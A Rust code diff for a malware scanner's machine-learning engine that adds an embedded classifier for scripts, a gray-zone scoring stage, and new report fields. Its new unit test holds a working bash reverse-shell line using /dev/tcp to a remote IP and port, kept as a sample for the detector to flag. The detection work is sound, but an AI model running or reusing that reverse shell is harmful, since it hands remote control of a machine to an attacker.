@@ -8,9 +8,12 @@
 
 pub mod authenticode;
 pub mod features;
+pub mod fusion;
 pub mod gbdt;
+pub mod grayzone;
 pub mod ordlookup;
 pub mod pe;
+pub mod script_feat;
 
 use crate::filetype::Kind;
 use crate::url::extract::Policy;
@@ -18,8 +21,37 @@ use anyhow::{bail, Context, Result};
 pub use gbdt::{EvalOutput, FeatureGroup, GbdtModel, MlBundle, ModelKind};
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicU64, Ordering};
-use std::sync::{Arc, RwLock};
+use std::sync::{Arc, OnceLock, RwLock};
 use std::time::{Instant, SystemTime};
+
+/// Built-in 7th specialist: 80-tree pure-Rust Script & Supply-Chain LightGBM model (30.6 KiB,
+/// Apache-2.0, trained on real malicious/benign PowerShell, Bash, Python, JS, PHP, reverse shells).
+static EMBEDDED_SCRIPT_SCML: &[u8] = include_bytes!("script_model.scml");
+
+/// Lazily parsed embedded Script specialist bundle (available offline even without `ml.scml`).
+pub fn embedded_script_bundle() -> Option<&'static MlBundle> {
+    static BUNDLE_CACHE: OnceLock<Option<MlBundle>> = OnceLock::new();
+    BUNDLE_CACHE
+        .get_or_init(|| MlBundle::from_bytes(EMBEDDED_SCRIPT_SCML).ok())
+        .as_ref()
+}
+
+/// Lazily parsed embedded Script specialist model (available offline even without `ml.scml`).
+pub fn embedded_script_model() -> Option<&'static GbdtModel> {
+    embedded_script_bundle().and_then(|b| b.get(ModelKind::Script))
+}
+
+/// Evaluate raw bytes using only the built-in embedded Script specialist (useful when `ml.scml`
+/// is not yet downloaded).
+pub fn evaluate_embedded_script(data: &[u8]) -> Option<MlReport> {
+    if data.len() > MAX_ML_BYTES || !script_feat::looks_like_script(data) {
+        return None;
+    }
+    let model = embedded_script_model()?;
+    let t0 = Instant::now();
+    let feats = script_feat::extract_script_features(data);
+    Some(build_report(model, &feats, data, t0))
+}
 
 /// Files smaller than this cannot carry meaningful binary/document structure for ML scoring.
 const MIN_ML_BYTES: usize = 256;
@@ -36,7 +68,7 @@ pub fn parse_policy(s: &str) -> Result<Policy> {
     })
 }
 
-/// Result of scoring one scanned file (or top-level object) with the ML engine.
+/// Result of scoring one scanned file (or unpacked inner object) with the ML engine.
 #[derive(Clone, Debug)]
 pub struct MlReport {
     pub model: ModelKind,
@@ -49,6 +81,10 @@ pub struct MlReport {
     pub indicator: String,
     /// Top positively contributing feature groups `(group_name, logit_delta)` from Saabas attribution.
     pub top_signals: Vec<(&'static str, f32)>,
+    /// Stage-2 gray-zone deep anomaly signals (non-empty only when Stage-2 ran on an ambiguous file).
+    pub grayzone_signals: Vec<&'static str>,
+    /// Optional inner object path when detected via Recursive Unpack-Then-Score ("X-Ray Vision").
+    pub object_path: Option<String>,
     pub elapsed_us: u64,
 }
 
@@ -64,8 +100,18 @@ impl MlReport {
             sigs.push_str(&format!("{{\"group\":{},\"contribution\":{delta:.3}}}", q(name)));
         }
         sigs.push(']');
+        let gz_field = if self.grayzone_signals.is_empty() {
+            String::new()
+        } else {
+            let arr = self.grayzone_signals.iter().map(|s| q(s)).collect::<Vec<_>>().join(",");
+            format!(",\"grayzone_signals\":[{arr}]")
+        };
+        let obj_field = match &self.object_path {
+            Some(p) => format!(",\"object_path\":{}", q(p)),
+            None => String::new(),
+        };
         format!(
-            "{{\"model\":{},\"score\":{:.4},\"threshold_report\":{:.3},\"threshold_alert\":{:.3},\"suspicious\":{},\"malicious\":{},\"indicator\":{},\"elapsed_us\":{},\"top_signals\":{sigs}}}",
+            "{{\"model\":{},\"score\":{:.4},\"threshold_report\":{:.3},\"threshold_alert\":{:.3},\"suspicious\":{},\"malicious\":{},\"indicator\":{},\"elapsed_us\":{},\"top_signals\":{sigs}{gz_field}{obj_field}}}",
             q(self.model.name()),
             self.score,
             self.threshold_report,
@@ -175,22 +221,26 @@ impl MlDbSlot {
 
     pub fn health_json(&self) -> String {
         let q = crate::http::json_escape;
+        let has_embedded_script = embedded_script_model().is_some();
         match self.current() {
             Some(d) => {
-                let models = d
-                    .bundle
-                    .models
-                    .iter()
-                    .map(|m| q(m.kind.name()))
-                    .collect::<Vec<_>>()
-                    .join(",");
+                let mut names: Vec<&str> = d.bundle.models.iter().map(|m| m.kind.name()).collect();
+                if has_embedded_script && !names.contains(&"script") {
+                    names.push("script");
+                }
+                let models = names.iter().map(|n| q(n)).collect::<Vec<_>>().join(",");
                 format!(
-                    "{{\"loaded\":true,\"models\":[{models}],\"metadata\":{},\"blake3\":{}}}",
+                    "{{\"loaded\":true,\"models\":[{models}],\"embedded_script\":{has_embedded_script},\"metadata\":{},\"blake3\":{}}}",
                     q(&d.bundle.metadata),
                     q(&crate::cvd::hex(&d.bundle.blake3)[..16]),
                 )
             }
-            None => "{\"loaded\":false,\"models\":[]}".to_string(),
+            None => {
+                let models = if has_embedded_script { "\"script\"" } else { "" };
+                format!(
+                    "{{\"loaded\":false,\"models\":[{models}],\"embedded_script\":{has_embedded_script}}}"
+                )
+            }
         }
     }
 
@@ -240,66 +290,93 @@ pub fn looks_like_apk(data: &[u8]) -> bool {
 /// Route raw file bytes to the best available specialist model in `bundle` and evaluate it.
 /// Returns `None` for unsupported file types or files outside `[MIN_ML_BYTES, MAX_ML_BYTES]`.
 pub fn evaluate_file(bundle: &MlBundle, data: &[u8], kind_hint: Option<Kind>) -> Option<MlReport> {
-    if data.len() < MIN_ML_BYTES || data.len() > MAX_ML_BYTES {
+    if data.len() > MAX_ML_BYTES {
         return None;
     }
     let t0 = Instant::now();
 
     // 1. PE files (Win32 / Win64 / DotNet)
-    let is_pe = matches!(kind_hint, Some(Kind::Pe)) || (data.len() >= 64 && data.starts_with(b"MZ"));
-    if is_pe {
-        if let Some(sub_kind) = pe::classify_pe(data) {
+    if data.len() >= MIN_ML_BYTES {
+        let is_pe = matches!(kind_hint, Some(Kind::Pe)) || (data.len() >= 64 && data.starts_with(b"MZ"));
+        if is_pe
+            && let Some(sub_kind) = pe::classify_pe(data)
+        {
             let model = bundle
                 .get(sub_kind)
                 .or_else(|| bundle.get(ModelKind::PeFallback))
                 .or_else(|| bundle.get(ModelKind::AllFallback))?;
             let (feats, _) = pe::extract_pe_features(data);
-            return Some(build_report(model, &feats, t0));
+            return Some(build_report(model, &feats, data, t0));
+        }
+
+        // 2. Linux/Unix ELF executables and shared objects
+        let is_elf = matches!(kind_hint, Some(Kind::Elf)) || data.starts_with(b"\x7fELF");
+        if is_elf {
+            let model = bundle
+                .get(ModelKind::Elf)
+                .or_else(|| bundle.get(ModelKind::AllFallback))?;
+            let feats = features::extract_generic(data);
+            return Some(build_report(model, &feats, data, t0));
+        }
+
+        // 3. PDF documents
+        let is_pdf = matches!(kind_hint, Some(Kind::Pdf))
+            || data.get(..1024).is_some_and(|h| memchr::memmem::find(h, b"%PDF-").is_some());
+        if is_pdf {
+            let model = bundle
+                .get(ModelKind::Pdf)
+                .or_else(|| bundle.get(ModelKind::AllFallback))?;
+            let feats = features::extract_generic(data);
+            return Some(build_report(model, &feats, data, t0));
+        }
+
+        // 4. Android APK packages
+        if looks_like_apk(data) {
+            let model = bundle
+                .get(ModelKind::Apk)
+                .or_else(|| bundle.get(ModelKind::AllFallback))?;
+            let feats = features::extract_generic(data);
+            return Some(build_report(model, &feats, data, t0));
         }
     }
 
-    // 2. Linux/Unix ELF executables and shared objects
-    let is_elf = matches!(kind_hint, Some(Kind::Elf)) || data.starts_with(b"\x7fELF");
-    if is_elf {
-        let model = bundle
-            .get(ModelKind::Elf)
-            .or_else(|| bundle.get(ModelKind::AllFallback))?;
-        let feats = features::extract_generic(data);
-        return Some(build_report(model, &feats, t0));
-    }
-
-    // 3. PDF documents
-    let is_pdf = matches!(kind_hint, Some(Kind::Pdf))
-        || data.get(..1024).is_some_and(|h| memchr::memmem::find(h, b"%PDF-").is_some());
-    if is_pdf {
-        let model = bundle
-            .get(ModelKind::Pdf)
-            .or_else(|| bundle.get(ModelKind::AllFallback))?;
-        let feats = features::extract_generic(data);
-        return Some(build_report(model, &feats, t0));
-    }
-
-    // 4. Android APK packages
-    if looks_like_apk(data) {
-        let model = bundle
-            .get(ModelKind::Apk)
-            .or_else(|| bundle.get(ModelKind::AllFallback))?;
-        let feats = features::extract_generic(data);
-        return Some(build_report(model, &feats, t0));
+    // 5. Scripts & supply-chain payloads (Bash, Python, JS, PowerShell, PHP, VBA, HTML <script>)
+    // Uses bundle's Script specialist if present, otherwise falls back to built-in embedded specialist.
+    if script_feat::looks_like_script(data) {
+        let model: Option<&GbdtModel> = match bundle.get(ModelKind::Script) {
+            Some(m) => Some(m),
+            None => embedded_script_model(),
+        };
+        if let Some(model) = model {
+            let feats = script_feat::extract_script_features(data);
+            return Some(build_report(model, &feats, data, t0));
+        }
     }
 
     None
 }
 
-fn build_report(model: &GbdtModel, feats: &[f32], t0: Instant) -> MlReport {
+fn build_report(model: &GbdtModel, feats: &[f32], raw_data: &[u8], t0: Instant) -> MlReport {
     let eval = model.evaluate_explained(feats);
-    let suspicious = eval.score >= model.threshold_report;
-    let malicious = eval.score >= model.threshold_alert;
+    let mut score = eval.score;
+    let mut grayzone_signals = Vec::new();
+
+    // Stage-2 Gray-Zone Deep Anomaly Analysis (only on ambiguous binary scores — zero cost on clean fast path!)
+    if model.kind != ModelKind::Script && score >= 0.35 && score < model.threshold_alert {
+        let gz = grayzone::analyze_grayzone(raw_data);
+        if gz.score_delta != 0.0 {
+            score = (score + gz.score_delta).clamp(0.0, 0.9999);
+            grayzone_signals = gz.signals;
+        }
+    }
+
+    let suspicious = score >= model.threshold_report;
+    let malicious = score >= model.threshold_alert;
     let indicator = format!("ML.ZeroDay.{}", model.kind.indicator_family());
     let top_signals = eval.top_positive_groups(4);
     MlReport {
         model: model.kind,
-        score: eval.score,
+        score,
         logit: eval.logit as f32,
         threshold_report: model.threshold_report,
         threshold_alert: model.threshold_alert,
@@ -307,6 +384,8 @@ fn build_report(model: &GbdtModel, feats: &[f32], t0: Instant) -> MlReport {
         malicious,
         indicator,
         top_signals,
+        grayzone_signals,
+        object_path: None,
         elapsed_us: t0.elapsed().as_micros() as u64,
     }
 }
@@ -362,6 +441,7 @@ pub fn default_report_threshold(kind: ModelKind) -> f32 {
         ModelKind::Elf => 0.70,
         ModelKind::Pdf => 0.75,
         ModelKind::Apk => 0.75,
+        ModelKind::Script => 0.70,
         ModelKind::AllFallback => 0.80,
     }
 }
@@ -374,6 +454,7 @@ pub fn default_alert_threshold(kind: ModelKind) -> f32 {
         ModelKind::Elf => 0.96,
         ModelKind::Pdf => 0.97,
         ModelKind::Apk => 0.96,
+        ModelKind::Script => 0.94,
         ModelKind::PeFallback => 0.93,
         ModelKind::AllFallback => 0.98,
     }
@@ -517,5 +598,20 @@ end of trees
         // Plain text file is not routed to ELF specialist
         let txt = vec![b'A'; 1024];
         assert!(evaluate_file(&bundle, &txt, None).is_none());
+    }
+
+    #[test]
+    fn embedded_script_specialist_detects_revshell_and_allows_benign() {
+        let model = embedded_script_model().expect("embedded script_model.scml loads");
+        assert_eq!(model.kind, ModelKind::Script);
+
+        let malicious_sh = b"#!/bin/bash\nexec 5<>/dev/tcp/198.51.100.42/4444; cat <&5 | while read line; do $line 2>&5 >&5; done\n";
+        let rep = evaluate_embedded_script(malicious_sh).expect("malicious shell scored");
+        assert!(rep.malicious, "expected reverse shell malicious, got score={}", rep.score);
+        assert_eq!(rep.indicator, "ML.ZeroDay.Script");
+
+        let benign_py = b"#!/usr/bin/env python3\nimport json\ndef format_greeting(name: str) -> str:\n    return json.dumps({'hello': name})\nif __name__ == '__main__':\n    print(format_greeting('world'))\n";
+        let rep_clean = evaluate_embedded_script(benign_py).expect("benign python scored");
+        assert!(!rep_clean.malicious, "false positive on benign script: score={}", rep_clean.score);
     }
 }
